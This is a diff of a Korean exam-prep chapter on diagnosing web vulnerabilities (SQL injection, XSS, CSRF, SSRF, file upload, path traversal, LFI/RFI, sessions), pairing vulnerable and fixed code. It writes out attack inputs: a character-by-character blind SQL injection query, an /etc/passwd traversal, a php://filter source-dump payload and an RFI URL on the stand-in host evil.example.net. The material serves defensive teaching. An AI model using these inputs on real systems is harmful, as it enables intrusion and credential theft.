@@ -12,7 +12,7 @@
 <h1>웹 애플리케이션 취약점 진단</h1>
 <p class="lead">실기 시험의 웹 문제는 대개 HTTP(HyperText Transfer Protocol) 요청과 응답 한 쌍, 서버 코드 몇 줄, 또는 접근 로그(Access Log) 몇 줄을 주고 "어떤 취약점(Vulnerability)인가, 무엇을 보고 그렇게 판단했는가, 코드를 어떻게 고치는가"를 묻는다. 이 장은 그 세 가지 증거를 읽는 법을 훈련한다. SQL 인젝션(SQL Injection)·크로스 사이트 스크립팅(XSS, Cross-Site Scripting)·사이트 간 요청 위조(CSRF, Cross-Site Request Forgery)·서버 측 요청 위조(SSRF, Server-Side Request Forgery)의 원리와 공격 유형 분류는 <a href="../../pilgi/vol2-concepts/s23-web-security-concept.html">필기 SECTION 23</a>에서, 보안약점(Weakness) 분류와 시큐어 코딩(Secure Coding) 원칙은 <a href="../../pilgi/vol2-concepts/s24-secure-coding-db-concept.html">필기 SECTION 24</a>에서 그림으로 다뤘으므로 여기서는 한두 문장으로만 되짚는다. 대신 진단자가 실제로 보내는 시험 입력, 응답에서 판정 근거를 찾는 자리, 취약 코드와 고친 코드의 줄 단위 차이, 답안 문장으로 바꾸는 법에 분량을 쓴다. 진단 예시의 입력은 취약 여부를 확인하는 데 필요한 최소한으로만 보이며, 실제 진단은 반드시 서면 허가를 받은 대상에만 한다.</p>
 
-<p><strong>기준:</strong> KISA(한국인터넷진흥원, Korea Internet &amp; Security Agency)가 주요정보통신기반시설(CII, Critical Information Infrastructure)의 취약점 점검용으로 낸 「2026 주요정보통신기반시설 기술적 취약점 분석·평가 방법 상세가이드」의 Web Application(웹) 21개 항목(이 장에서는 "2026판 기반시설 가이드"로 줄여 부른다)과 행정안전부 소프트웨어 보안약점 기준(행정안전부고시 제2025-1호 별표 3, 이 장에서는 "KISA 소프트웨어 보안약점 항목명"이라 부른다). 점검 항목명과 보안약점 항목명은 원문 그대로 쓰고, 본문 서술은 일반 용어로 쓴다. 두 문서의 항목 대응은 13절 표에 모았다.</p>
+<p><strong>기준:</strong> KISA(한국인터넷진흥원, Korea Internet &amp; Security Agency)가 주요정보통신기반시설(CII, Critical Information Infrastructure)의 취약점 점검용으로 낸 「2026 주요정보통신기반시설 기술적 취약점 분석·평가 방법 상세가이드」의 Web Application(웹) 21개 항목(이 장에서는 "2026판 기반시설 가이드"로 줄여 부른다)과 행정안전부 소프트웨어 보안약점 기준(행정안전부고시 제2025-1호 별표 3). 뒤의 것은 행정안전부가 고시하지만, 행정안전부와 KISA가 함께 펴내는 소프트웨어 개발보안 가이드·보안약점 진단가이드가 이 고시의 항목명을 그대로 쓰고 수험서도 흔히 KISA 이름으로 부르므로 이 장에서도 "KISA 소프트웨어 보안약점 항목명"이라 부른다. 어느 이름으로 부르든 같은 항목 체계다. 점검 항목명과 보안약점 항목명은 원문 그대로 쓰고, 본문 서술은 일반 용어로 쓴다. 두 문서의 항목 대응은 13절 표에 모았다.</p>
 
 <nav class="toc">
 <strong>이 장의 순서</strong>
@@ -207,12 +207,14 @@ Oracle  ORA-01756: quoted string not properly terminated</code></pre>
 <text x="565" y="222" class="t-c t-s">조건 거짓 + SLEEP(5)</text>
 <text x="400" y="244" class="t-c t-s">시험 입력 예(MySQL): 10 AND IF(1=1,SLEEP(5),0) / 10 AND IF(1=2,SLEEP(5),0)</text>
 </svg>
-<figcaption><b>그림 K11-4</b> 시간 기반 블라인드 SQL 인젝션의 판정(값은 예시). 화면은 셋 다 같지만, 조건이 참일 때만 지연 함수가 실행되어 응답이 5초 늦다. 지연 함수 이름은 DBMS마다 다르다(MSSQL <code>WAITFOR DELAY</code>, PostgreSQL <code>pg_sleep</code>).</figcaption>
+<figcaption><b>그림 K11-4</b> 시간 기반 블라인드 SQL 인젝션의 판정(값은 예시). 조건이 참인 요청과 거짓인 요청은 화면이 같다(<code>SLEEP</code>도 0을 돌려주므로 <code>IF</code>의 결과가 어느 쪽이든 0이 되어 둘 다 "상품 없음"). 그런데 참일 때만 지연 함수가 실행되어 응답이 5초 늦다. 조건 하나가 한 행에서만 평가되도록 번호처럼 한 행만 고르는 파라미터에서 시험한다(조건이 여러 행에서 평가되면 행마다 지연 함수가 실행될 수 있어 지연이 크게 늘어난다). 지연 함수 이름은 DBMS마다 다르다(MSSQL <code>WAITFOR DELAY</code>, PostgreSQL <code>pg_sleep</code>).</figcaption>
 </figure>
+
+<p>불리언 기반이든 시간 기반이든 데이터를 꺼내는 방법은 같다. 조건 자리에 <code>1=1</code> 대신 "알고 싶은 값의 한 글자"에 대한 질문을 넣는다. 예를 들어 <code>ASCII(SUBSTRING(DATABASE(),1,1))&gt;109</code>는 "현재 DB 이름의 첫 글자 코드값이 109보다 큰가"라는 질문이다(<code>SUBSTRING</code>이 한 글자를 잘라 내고 <code>ASCII</code>가 그 코드값을 돌려준다). <code>&gt;109</code>가 참이고 <code>&gt;110</code>이 거짓이면 그 글자의 코드값은 110이다. 범위를 반씩 좁히는 질문을 반복하면 한 글자에 일곱 번 안팎의 요청으로 값이 정해진다.</p>
 
 <h3>판독: 입력을 끼워 완성된 질의로 읽는다</h3>
 
-<p>지문이 공격 입력과 코드(또는 질의 템플릿)를 함께 주면, 입력을 템플릿의 자리에 글자 그대로 끼워 <strong>DB가 실제로 받는 문장</strong>을 먼저 적는다. 그 문장에서 개발자가 연 따옴표가 어디서 닫히고, 남은 부분이 조건·새 SELECT·주석 가운데 무엇이 되었는지를 읽으면 공격 유형과 결과가 나온다. 아래 템플릿은 로그인 <code>SELECT * FROM member WHERE user_id = '①' AND user_pw = '②'</code>와 위 (가)의 상품 조회 <code>SELECT name, price FROM goods WHERE id = ③</code>이다(MySQL 기준).</p>
+<p>지문이 공격 입력과 코드(또는 질의 템플릿)를 함께 주면, 입력을 템플릿의 자리에 글자 그대로 끼워 <strong>DB가 실제로 받는 문장</strong>을 먼저 적는다. 그 문장에서 개발자가 연 따옴표가 어디서 닫히고, 남은 부분이 조건·새 SELECT·주석 가운데 무엇이 되었는지를 읽으면 공격 유형과 결과가 나온다. 아래 템플릿은 로그인 <code>SELECT * FROM member WHERE user_id = '①' AND user_pw = '②'</code>와, 아래 "코드에서 찾기"의 (가)와 같은 상품 조회 <code>SELECT name, price FROM goods WHERE id = ③</code>이다(MySQL 기준).</p>
 
 <div class="tbl-wrap">
 <table>
@@ -226,7 +228,7 @@ Oracle  ORA-01756: quoted string not properly terminated</code></pre>
 </table>
 </div>
 
-<p>접근 로그로 주어지면 같은 일을 URL 디코딩부터 하고 한다. 아래는 같은 출발지에서 1분 사이에 남은 줄이다(예시, 로그 형식은 아파치 combined 형식에서 뒤를 줄였다).</p>
+<p>접근 로그로 주어지면 같은 일을 URL 디코딩부터 하고 한다. 아래는 같은 출발지에서 1분 사이에 남은 줄이다(예시). 아파치 웹 서버의 Combined 로그 형식(Combined Log Format)은 한 줄에 출발지 IP, 사용자 식별 두 칸(보통 <code>-</code>), 시각, 따옴표 안의 요청 줄(메서드·URL·프로토콜), 상태 코드, 응답 본문 크기(바이트), Referer, User-Agent를 차례로 적는다. 아래 예는 끝의 Referer·User-Agent를 줄였으므로 줄 끝의 두 숫자가 상태 코드와 응답 크기다.</p>
 
 <pre><code>1  203.0.113.45 - - [08/Dec/2026:10:15:02 +0900] "GET /goods/view?id=10%20ORDER%20BY%203 HTTP/1.1" 500 1388
 2  203.0.113.45 - - [08/Dec/2026:10:15:09 +0900] "GET /goods/view?id=10%20ORDER%20BY%202 HTTP/1.1" 200 5120
@@ -258,7 +260,7 @@ $res = mysqli_query($conn, "SELECT * FROM member WHERE user_id = '$user'");
 <ul>
 <li>(가) 2행이 소스, 3행의 <code>+ id</code>가 결합, 5행 <code>executeQuery(sql)</code>이 싱크다. 숫자형이라 따옴표조차 필요 없다: <code>id=10 OR 1=1</code>이면 전체 상품이 나온다.</li>
 <li>(나) PHP는 큰따옴표 문자열 안의 <code>$user</code>를 그대로 치환한다. 결합 연산자(<code>.</code>)가 보이지 않아도 결합이다.</li>
-<li>(다) MyBatis에서 <code>${}</code>는 값을 SQL 문장에 문자열로 끼워 넣고, <code>#{}</code>는 Prepared Statement의 <code>?</code> 자리에 값으로 묶는다. 코드 리뷰에서 <code>${</code>를 찾는 것이 진단의 첫걸음이다.</li>
+<li>(다) MyBatis는 SQL 문을 XML 매퍼(Mapper) 파일에 적어 두고 자바 코드와 연결해 주는 DB 연동 도구이고, <code>${}</code>와 <code>#{}</code>는 그 매퍼 안에서 값을 넣는 자리표시 문법이다. <code>${}</code>는 값을 SQL 문장에 문자열로 끼워 넣고, <code>#{}</code>는 Prepared Statement의 <code>?</code> 자리에 값으로 묶는다. 코드 리뷰에서 <code>${</code>를 찾는 것이 진단의 첫걸음이다.</li>
 </ul>
 
 <figure class="fig">
@@ -312,7 +314,7 @@ ORDER BY ${sortColumn}     &lt;!-- sortColumn은 자바 코드에서 name/price/
 </table>
 
 <div class="deep"><strong>심화 — Prepared Statement는 어디서 "준비"되는가</strong>
-<p>Prepared Statement(매개변수화 쿼리)는 원래 DB 서버가 문장을 먼저 파싱해 실행 계획을 만들고, 값은 나중에 별도 메시지로 받는 방식이다. 그런데 드라이버에 따라서는 서버 준비를 흉내만 내는 에뮬레이션(Emulation) 모드가 있다. PHP PDO의 MySQL 드라이버는 기본값으로 에뮬레이션을 써서, 드라이버가 값을 이스케이프해 문장에 끼운 뒤 한 번에 보낸다. 드라이버가 연결 문자셋을 정확히 알고 있으면 이것도 안전하게 동작하지만, 문자셋을 DSN이 아니라 별도의 <code>SET NAMES</code> 문으로 바꿔 드라이버가 실제 문자셋을 모른 채 이스케이프하면, 일부 멀티바이트 문자셋에서 이스케이프가 어긋난 사례가 알려져 있다. 그래서 실무에서는 DSN에 문자셋을 명시하고 <code>PDO::ATTR_EMULATE_PREPARES</code>를 끄도록 권한다. 시험 답안은 "Prepared Statement 사용"으로 충분하다.</p>
+<p>Prepared Statement(매개변수화 쿼리)는 원래 DB 서버가 문장을 먼저 파싱해 실행 계획을 만들고, 값은 나중에 별도 메시지로 받는 방식이다. 그런데 드라이버에 따라서는 서버 준비를 흉내만 내는 에뮬레이션(Emulation) 모드가 있다. PHP PDO의 MySQL 드라이버는 기본값으로 에뮬레이션을 써서, 드라이버가 값을 이스케이프해 문장에 끼운 뒤 한 번에 보낸다. 드라이버가 연결 문자셋을 정확히 알고 있으면 이것도 안전하게 동작하지만, 문자셋을 DSN(Data Source Name, 드라이버에 넘기는 DB 접속 문자열)이 아니라 별도의 <code>SET NAMES</code> 문으로 바꿔 드라이버가 실제 문자셋을 모른 채 이스케이프하면, 일부 멀티바이트 문자셋에서 이스케이프가 어긋난 사례가 알려져 있다. 그래서 실무에서는 DSN에 문자셋을 명시하고 <code>PDO::ATTR_EMULATE_PREPARES</code>를 끄도록 권한다. 시험 답안은 "Prepared Statement 사용"으로 충분하다.</p>
 </div>
 
 <div class="tip"><strong>답안 쓰는 법</strong>
@@ -351,7 +353,7 @@ ORDER BY ${sortColumn}     &lt;!-- sortColumn은 자바 코드에서 name/price/
 <text x="20" y="204" class="t-m">var q = 'zq7x"'&lt;&gt;';</text><text x="480" y="204">스크립트 문자열</text><text x="610" y="204" class="t-bad">취약</text>
 <text x="360" y="252" class="t-c t-s">한 응답 안에서도 자리마다 판정이 다르다. 한 곳이라도 살아 나오면 그 파라미터는 취약이다</text>
 </svg>
-<figcaption><b>그림 K11-6</b> 반사형 XSS의 판정. 첫 줄은 다섯 문자가 모두 HTML 엔티티로 바뀌었다. 둘째 줄은 큰따옴표가 <code>value</code> 속성을 닫아 버리므로 뒤에 이벤트 속성을 덧붙일 수 있고, 셋째 줄은 작은따옴표가 자바스크립트 문자열을 닫는다.</figcaption>
+<figcaption><b>그림 K11-6</b> 반사형 XSS의 판정. 첫 줄은 표식의 네 특수문자(<code>" ' &lt; &gt;</code>)가 모두 HTML 엔티티로 바뀌었다. 둘째 줄은 큰따옴표가 <code>value</code> 속성을 닫아 버리므로 뒤에 이벤트 속성을 덧붙일 수 있고, 셋째 줄은 작은따옴표가 자바스크립트 문자열을 닫는다.</figcaption>
 </figure>
 
 <p>표식이 살아 나온 뒤에야 확인용 입력을 넣는다. 확인용 입력은 대화상자 하나를 띄우는 정도로 충분하다. 문맥에 따라 모양이 달라진다.</p>
@@ -431,7 +433,7 @@ ORDER BY ${sortColumn}     &lt;!-- sortColumn은 자바 코드에서 name/price/
 
 <ul>
 <li>(가) <code>&lt;%= %&gt;</code> 표현식은 값을 아무 변환 없이 출력한다. JSP에서 이 표현식에 요청 값이 들어가면 취약 후보다.</li>
-<li>(가') <code>c:out</code>과 <code>fn:escapeXml</code>은 <code>&lt; &gt; &amp; ' "</code> 다섯 문자를 엔티티로 바꾼다. <code>c:out</code>에 <code>escapeXml="false"</code>가 붙어 있으면 다시 취약하다.</li>
+<li>(가') JSTL(JSP Standard Tag Library, JSP 표준 태그 라이브러리)은 JSP에서 출력·반복 같은 일을 자바 코드 대신 태그로 쓰게 해 주는 표준 태그 모음이다. 그 출력 태그 <code>c:out</code>과 함수 <code>fn:escapeXml</code>은 <code>&lt; &gt; &amp; ' "</code> 다섯 문자를 엔티티로 바꾼다. <code>c:out</code>에 <code>escapeXml="false"</code>가 붙어 있으면 다시 취약하다.</li>
 <li>(나') <code>ENT_QUOTES</code>는 작은따옴표까지 바꾸라는 플래그다. PHP 8.1부터는 기본값에 포함되지만, 버전에 기대지 말고 명시하는 것이 답안으로 안전하다.</li>
 </ul>
 
@@ -577,7 +579,7 @@ if (sent == null || saved == null
 }</code></pre>
 
 <ul>
-<li>4~6행: CSPRNG(Cryptographically Secure PRNG)인 <code>SecureRandom</code>으로 32바이트를 만든다. 시각·순번·사용자 ID로 만든 토큰은 예측되므로 의미가 없다.</li>
+<li>4~6행: CSPRNG(Cryptographically Secure PRNG, 앞선 출력으로 다음 값을 추측할 수 없게 만든 의사난수 생성기)인 <code>SecureRandom</code>으로 32바이트를 만든다. 시각·순번·사용자 ID로 만든 토큰은 예측되므로 의미가 없다.</li>
 <li>9행: 토큰은 숨은 필드(또는 요청 헤더)로 보낸다. 쿠키에만 넣으면 브라우저가 자동으로 붙여 보내므로 증거가 되지 못한다.</li>
 <li>14~16행: 비교는 길이·내용 전체가 같은지 본다. <code>MessageDigest.isEqual</code>은 비교 시간이 내용에 따라 달라지지 않게 만든 함수다.</li>
 </ul>
@@ -587,7 +589,7 @@ if (sent == null || saved == null
 <tbody>
 <tr><td>CSRF 토큰(CSRF Token)</td><td>공격자가 모르는 값을 요구한다</td><td>같은 사이트의 XSS로 토큰이 읽히면 무력. 토큰을 GET URL에 넣으면 Referer·로그로 샌다</td></tr>
 <tr><td>재인증(현재 비밀번호, 추가 인증)</td><td>공격자가 모르는 비밀을 요구한다</td><td>사용자 불편. 비밀번호 변경·송금 같은 중요 기능에 한정</td></tr>
-<tr><td>SameSite 쿠키(<code>Lax</code>, <code>Strict</code>)</td><td>다른 사이트에서 시작한 요청에 쿠키를 싣지 않는다(<code>Lax</code>는 아래 예외가 있다)</td><td>보조 대책. <code>Lax</code>는 다른 사이트에서 시작한 최상위 GET 이동(링크 클릭 등)에는 쿠키를 싣는다(GET으로 상태를 바꾸는 기능은 막지 못한다). 같은 사이트의 다른 하위 도메인에서 오는 요청은 막지 못한다</td></tr>
+<tr><td>SameSite 쿠키(<code>Lax</code>, <code>Strict</code>)</td><td>다른 사이트에서 시작한 요청에 쿠키를 싣지 않는다. <code>Strict</code>는 링크를 눌러 이동하는 최상위 GET까지 포함해 예외 없이 싣지 않고, <code>Lax</code>는 아래 예외가 있다</td><td>보조 대책. <code>Lax</code>는 다른 사이트에서 시작한 최상위 GET 이동(링크 클릭 등)에는 쿠키를 싣는다(GET으로 상태를 바꾸는 기능은 막지 못한다). 같은 사이트의 다른 하위 도메인에서 오는 요청은 막지 못한다</td></tr>
 <tr><td>Origin·Referer 검사</td><td>요청이 시작된 출처를 확인한다</td><td>헤더가 빠지는 경우의 처리 정책이 필요. 단독 대책으로 쓰지 않는다</td></tr>
 <tr><td>상태 변경은 POST 등으로만</td><td>이미지 태그 한 줄로 일어나는 공격을 없앤다</td><td>POST만으로는 막지 못한다(위 재현 페이지)</td></tr>
 </tbody>
@@ -627,7 +629,8 @@ if (sent == null || saved == null
 <path d="M400 116 L478 48" class="ln-bad-dash" marker-end="url(#k11a10b)"/>
 <path d="M400 128 L478 128" class="ln-bad-dash" marker-end="url(#k11a10b)"/>
 <path d="M400 140 L478 208" class="ln-bad-dash" marker-end="url(#k11a10b)"/>
-<text x="300" y="58" class="t-c t-s">외부에서 내부로 직접 연결: 방화벽이 차단</text>
+<path d="M70 100 L70 84 L168 84" class="ln-bad-dash"/><path d="M182 76 L198 92 M198 76 L182 92" class="ln-bad"/>
+<text x="300" y="58" class="t-c t-s">외부에서 내부로 직접 연결: 방화벽이 차단(×)</text>
 <text x="360" y="266" class="t-c t-s">실선: 허용된 경로(url 파라미터를 담은 정상 HTTP 요청) / 점선: 웹 서버가 대신 보내는 내부 요청</text>
 </svg>
 <figcaption><b>그림 K11-10</b> SSRF의 경로. 공격자가 직접은 닿을 수 없는 세 곳에, 내부망 안쪽에 있는 웹 서버가 대신 요청을 보낸다. 클라우드의 인스턴스 메타데이터 서비스(IMDS, Instance Metadata Service)에서 임시 자격 증명을 가져가면 서버 한 대를 넘어 클라우드 계정 자원까지 위험해진다.</figcaption>
@@ -783,7 +786,7 @@ system("ping -c 1 " . escapeshellarg($ip));
 <ul>
 <li>(가) 3행: <code>sh -c</code> 뒤의 문자열 전체를 셸이 해석한다. 윈도우의 <code>cmd.exe /c</code>도 같다.</li>
 <li>(가') 6행: 허용할 문자만 정규식으로 통과시키는 허용 목록 검증. 첫 글자를 영숫자로 제한해, <code>-</code>로 시작하는 입력이 nslookup의 옵션으로 해석되지 않게 한다(아래 심화의 인자 삽입). 7행은 셸을 거치지 않고 프로그램과 인자를 따로 넘긴다.</li>
-<li>(나') <code>filter_var</code>로 IPv4 형식인지 먼저 확인하고, <code>escapeshellarg</code>로 값을 작은따옴표로 감싼 인자 하나로 만든다.</li>
+<li>(나') <code>filter_var</code>로 IPv4 형식인지 먼저 확인하고, <code>escapeshellarg</code>로 값을 작은따옴표로 감싼 인자 하나로 만든다. 이름이 비슷한 <code>escapeshellcmd</code>와 혼동하지 않는다. <code>escapeshellcmd</code>는 명령 문자열 전체에서 메타문자만 무력화할 뿐이어서, 입력이 <code>-</code>로 시작해 그 프로그램의 옵션으로 해석되는 것(아래 심화의 인자 삽입)은 막지 못한다. 값 하나를 넘길 때의 답은 <code>escapeshellarg</code>다.</li>
 <li>가장 좋은 대책은 외부 명령을 부르지 않는 것이다. 이름 해석·파일 압축처럼 언어 라이브러리 함수로 할 수 있는 일은 라이브러리로 한다. 웹 서버 계정의 권한을 최소로 두는 것은 피해를 줄이는 보완책이다.</li>
 </ul>
 
@@ -867,7 +870,7 @@ GET /upload/board/photo.jsp HTTP/1.1      →   HTTP/1.1 200 OK
 <rect x="380" y="246" width="320" height="40" rx="6" class="bx-proc"/><text x="540" y="271" class="t-c">권한 확인 후 바이트로만 전송</text>
 <path d="M540 220 L540 246" class="ln" marker-end="url(#k11a13)"/>
 </svg>
-<figcaption><b>그림 K11-12</b> 저장 위치가 판정을 가른다. 오른쪽은 파일에 붙는 URL이 아예 없으므로 내용이 스크립트여도 서버가 실행하지 않고, 다운로드 스크립트가 <code>Content-Disposition: attachment</code>로 내려보낸다.</figcaption>
+<figcaption><b>그림 K11-12</b> 저장 위치가 판정을 가른다. 왼쪽의 WAS(Web Application Server, 톰캣처럼 JSP·서블릿을 실행하는 서버)는 웹 루트 안의 <code>.jsp</code> 파일을 요청받으면 내려주지 않고 실행한다. 오른쪽은 파일에 붙는 URL이 아예 없으므로 내용이 스크립트여도 서버가 실행하지 않고, 다운로드 스크립트가 <code>Content-Disposition: attachment</code>로 내려보낸다.</figcaption>
 </figure>
 
 <h3>흔한 우회와 그것을 막는 검증</h3>
@@ -959,7 +962,7 @@ fileDao.insert(saved, orig, ext, loginUser);       // 원래 이름·소유자�
 <!-- ====================================================== 8 -->
 <h2 id="s8">8. 파일 다운로드와 경로 조작</h2>
 
-<p>경로 조작(Path Traversal)은 사용자 입력이 파일 경로의 일부로 쓰일 때 <code>../</code> 같은 상위 디렉터리 표기로 의도된 디렉터리를 벗어나, 서버의 다른 파일을 읽거나 쓰게 되는 취약점이다. 경로 순회, 디렉터리 트래버설(Directory Traversal)이라고도 한다. 다운로드 기능에서 가장 흔하게 나타나므로 진단 항목도 보통 "파일 다운로드"로 묶인다. KISA 소프트웨어 보안약점은 경로 조작과 자원 삽입(Resource Injection, 입력으로 포트·파일 같은 자원 식별자를 정하게 되는 약점)을 한 항목 "경로 조작 및 자원 삽입"으로 묶는다. 2026판 기반시설 가이드는 이것을 "파일 다운로드" 항목에서 점검하며, 그 항목 설명 안에서 "경로 추적"이라 부른다(옛 판을 따른 교재에서는 "경로 추적"이 독립 항목 이름으로 나오기도 한다).</p>
+<p>경로 조작(Path Traversal)은 사용자 입력이 파일 경로의 일부로 쓰일 때 <code>../</code> 같은 상위 디렉터리 표기로 의도된 디렉터리를 벗어나, 서버의 다른 파일을 읽거나 쓰게 되는 취약점이다. 경로 순회, 디렉터리 트래버설(Directory Traversal)이라고도 한다. 다운로드 기능에서 가장 흔하게 나타나므로 진단 항목도 보통 "파일 다운로드"로 묶인다. 문서마다 항목 이름이 달라 이름이 여럿 나오는데, 그 대응은 이 절 끝 "자주 틀리는 점"과 13절 표에 모았다. 여기서는 원리부터 본다.</p>
 
 <pre><code>GET /download.jsp?file=../../../../etc/passwd HTTP/1.1
 Host: shop.example.com
@@ -1050,6 +1053,7 @@ if ($path === false || strpos($path, '/var/www/app/files/') !== 0) { http_respon
 <ul>
 <li>경로 조작은 파일을 "읽어 내려보내는" 문제이고, 다음 절의 파일 삽입은 파일을 "실행하는" 문제다. 같은 <code>../</code>가 보여도 코드가 <code>include</code>인지 파일 읽기인지로 구별한다.</li>
 <li><code>../</code> 문자열 제거만으로는 막지 못한다(<code>....//</code>, 인코딩, 절대 경로). 필터링을 답할 때는 반드시 정규화 후 범위 검사를 함께 쓴다.</li>
+<li>항목 이름: KISA 소프트웨어 보안약점은 경로 조작과 자원 삽입(Resource Injection, 입력으로 포트·파일 같은 자원 식별자를 정하게 되는 약점)을 한 항목 "경로 조작 및 자원 삽입"으로 묶는다. 2026판 기반시설 가이드는 이것을 "파일 다운로드" 항목에서 점검하며, 그 항목 설명 안에서 "경로 추적"이라 부른다(옛 판을 따른 교재에서는 "경로 추적"이 독립 항목 이름으로 나오기도 한다).</li>
 </ul>
 </div>
 
@@ -1069,10 +1073,12 @@ include($page);
 <tbody>
 <tr><td><code>?page=notice.php</code></td><td>공지 화면(기준)</td><td>-</td></tr>
 <tr><td><code>?page=../../../../etc/passwd</code></td><td>계정 파일 내용이 화면에 출력</td><td>LFI 취약. PHP 코드가 아닌 파일은 그 내용이 그대로 출력된다</td></tr>
-<tr><td><code>?page=php://filter/convert.base64-encode/resource=config.php</code></td><td>Base64 문자열 한 덩어리 출력</td><td>LFI 취약. 디코딩하면 <code>config.php</code>의 소스(DB 계정 등). <code>allow_url_include = Off</code>여도 성립한다(<code>php://filter</code>의 제한은 감싼 대상을 따르는데, 여기서 대상 <code>resource=config.php</code>는 서버 안의 로컬 파일이다)</td></tr>
+<tr><td><code>?page=php://filter/convert.base64-encode/resource=config.php</code></td><td>Base64 문자열 한 덩어리 출력</td><td>LFI 취약. 디코딩하면 <code>config.php</code>의 소스(DB 계정 등). <code>allow_url_include = Off</code>여도 성립한다(표 아래 설명)</td></tr>
 <tr><td><code>?page=http://evil.example.net/t.txt</code></td><td>외부 파일 속 PHP 코드가 실행됨</td><td>RFI 취약. PHP 설정 <code>allow_url_include</code>가 켜져 있을 때만 가능(이 설정은 <code>allow_url_fopen</code>도 켜져 있어야 동작한다. 기본값은 <code>allow_url_fopen</code> On, <code>allow_url_include</code> Off)</td></tr>
 </tbody>
 </table>
+
+<p>셋째 줄의 <code>php://</code>는 PHP가 파일 함수(<code>include</code>, <code>fopen</code> 등)에 주는 내장 주소 형식, 곧 스트림 래퍼(Stream Wrapper)다. 그중 <code>php://filter</code>는 <code>resource=</code> 뒤에 적은 다른 대상을 대신 읽어 주면서 중간에 변환 필터를 거친다. 여기서는 <code>convert.base64-encode</code> 필터가 <code>config.php</code>의 내용을 Base64 문자열로 바꾸므로, <code>include</code>가 받는 것은 PHP 코드가 아니라 글자 덩어리다. 그래서 실행되지 않고 소스 전체가 화면에 출력된다. <code>allow_url_include</code>가 막는 것은 원격 URL 같은 외부 대상을 포함하는 일인데, <code>php://filter</code> 자체는 그 제한 대상이 아니고 감싼 대상(<code>resource=</code>)의 제한을 그대로 따른다. 감싼 대상이 서버 안의 로컬 파일(<code>config.php</code>)이면 원격 포함이 아니므로 <code>allow_url_include = Off</code>에 걸리지 않는다. 반대로 <code>resource=http://…</code>처럼 원격 URL을 감싸면 RFI와 같은 제한을 받는다.</p>
 
 <figure class="fig">
 <svg viewBox="0 0 720 260" role="img" xmlns="http://www.w3.org/2000/svg"><title>LFI와 RFI의 흐름</title><defs><marker id="k11a16" viewBox="0 0 10 10" refX="9" refY="5" markerWidth="7" markerHeight="7" orient="auto"><path class="ah" d="M0 0L10 5L0 10z"/></marker><marker id="k11a16b" viewBox="0 0 10 10" refX="9" refY="5" markerWidth="7" markerHeight="7" orient="auto"><path class="ah-bad" d="M0 0L10 5L0 10z"/></marker></defs>
@@ -1106,7 +1112,7 @@ open_basedir      = /var/www/app/   ; PHP가 열 수 있는 디렉터리 제한<
 
 <ul>
 <li>2~4행: 입력이 파일 이름이 되지 않는다. 목록에 없는 키는 기본 페이지로 바뀐다. 허용 목록 대응의 가장 단순한 형태다.</li>
-<li>8행: RFI는 이 설정이 꺼져 있으면 성립하지 않는다. 진단 결과 RFI가 되었다면 이 값과 9행의 <code>allow_url_fopen</code>이 모두 켜져 있다는 뜻이다. 단, 이 설정은 <code>php://filter</code>로 로컬 파일을 읽는 LFI는 막지 못한다.</li>
+<li>8행: RFI는 이 설정이 꺼져 있으면 성립하지 않는다. 진단 결과 RFI가 되었다면 이 값과 9행의 <code>allow_url_fopen</code>이 모두 켜져 있다는 뜻이다. 단, 이 설정은 <code>php://filter</code>로 로컬 파일을 읽는 LFI는 막지 못한다(감싼 대상이 로컬 파일이라 원격 포함이 아니다. 표 아래 설명).</li>
 <li>10행: <code>open_basedir</code>는 LFI가 남아 있어도 읽을 수 있는 범위를 줄이는 보완책이다.</li>
 </ul>
 
@@ -1156,7 +1162,7 @@ itemNo=1042&amp;qty=1&amp;price=100</code></pre>
 <table>
 <thead><tr><th>유형</th><th>진단 방법</th><th>취약 판정</th><th>대응</th></tr></thead>
 <tbody>
-<tr><td>가격·수량 변조</td><td><code>price</code>, <code>qty</code>를 바꾸거나 음수·0을 넣는다</td><td>바꾼 금액대로 처리</td><td>금액은 서버가 DB 단가로 다시 계산, 수량 범위 검증</td></tr>
+<tr><td>가격·수량 변조</td><td><code>price</code>, <code>qty</code>를 바꾸거나 음수·0을 넣는다</td><td>바꾼 금액대로 처리</td><td>금액은 서버가 DB 단가로 다시 계산, 할인율도 서버에 저장된 쿠폰 정보로 정함, 수량 범위 검증</td></tr>
 <tr><td>IDOR</td><td>게시글·주문·파일 번호를 다른 사용자 것으로 바꾼다</td><td>남의 자원이 보이거나 수정됨</td><td>조회 조건에 소유자(세션의 사용자 ID)를 함께 건다</td></tr>
 <tr><td>강제 브라우징</td><td>일반 사용자 세션으로 <code>/admin/…</code> URL을 직접 요청</td><td>관리 기능 화면·처리 성공</td><td>모든 관리 URL에 서버 측 역할 검사(공통 필터)</td></tr>
 <tr><td>쿠키 변조</td><td><code>Cookie: role=user</code>를 <code>role=admin</code>으로</td><td>관리자 권한 획득</td><td>권한은 서버 세션에만 둔다. 쿠키 값을 권한 판단에 쓰지 않는다</td></tr>
@@ -1193,7 +1199,7 @@ payment.charge(loginUser, item.getPrice() * qty);</code></pre>
 <!-- ====================================================== 11 -->
 <h2 id="s11">11. 세션 관리</h2>
 
-<p>세션 관리 취약점은 로그인 상태를 나타내는 세션 ID의 생성·전달·갱신·만료 가운데 한 곳이 허술해, 공격자가 남의 세션 ID를 추측하거나 훔치거나 미리 심어 그 사용자로 행세할 수 있게 되는 취약점이다. 세션 ID는 사실상 "로그인이 끝난 비밀번호"이므로, 진단은 네 단계를 하나씩 본다. 2026판 기반시설 가이드는 세션 만료 기간 설정, 예측 가능한 세션 ID 생성, 고정된 세션 ID 발행을 모두 "불충분한 세션 관리" 한 항목에서 점검한다. 쿠키에 담긴 권한·사용자 값을 바꿔 보는 시험은 "쿠키 변조"(10절), 세션 ID나 중요 정보가 평문 HTTP로 오가는지는 "데이터 평문 전송"(13절 표)에서 따로 본다. 세션 고정(Session Fixation)과 세션 하이재킹(Session Hijacking)의 원리는 <a href="../../pilgi/vol2-concepts/s23-web-security-concept.html#s10">필기 SECTION 23의 10절</a>에 있다.</p>
+<p>세션 관리 취약점은 로그인 상태를 나타내는 세션 ID의 생성·전달·갱신·만료 가운데 한 곳이 허술해, 공격자가 남의 세션 ID를 추측하거나 훔치거나 미리 심어 그 사용자로 행세할 수 있게 되는 취약점이다. 세션 ID는 사실상 "로그인이 끝난 비밀번호"이므로, 진단은 네 단계를 하나씩 본다. 점검 항목 이름은 이 절 끝 "자주 틀리는 점"에 모았다. 세션 고정(Session Fixation)과 세션 하이재킹(Session Hijacking)의 원리는 <a href="../../pilgi/vol2-concepts/s23-web-security-concept.html#s10">필기 SECTION 23의 10절</a>에 있다.</p>
 
 <pre><code>HTTP/1.1 302 Found
 Location: /main.do
